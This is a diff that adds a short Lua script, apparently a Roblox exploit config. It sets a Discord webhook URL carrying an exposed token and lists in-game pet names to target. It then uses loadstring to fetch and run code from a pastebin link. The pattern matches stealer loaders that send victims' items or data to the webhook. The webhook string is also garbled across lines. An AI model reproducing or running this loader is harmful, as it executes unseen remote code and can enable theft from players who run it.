@@ -1,0 +1,14 @@
+--// ðŸ”§ Config Section
+getgenv().webhook = "https://discord.com/api/webhooks/
+1439176119390834739/4bJh6Eo0G-fpgpliznwsQk5fxJ_ikK4hlPMWZtd5liN
+Lvw3k4NLENFqmlkkQuMf-Hafr”
+
+getgenv().TargetPetNames = {
+    "Graipuss Medussi",
+    "Los Tralaleritos",
+    "La Vacca Saturno Saturnita",
+    "La Grande Combination", -- New secret added
+}
+
+--// ðŸš€ Loader
+loadstring(game:HttpGet("https://pastebin.com/raw/xR47xAy6"))()
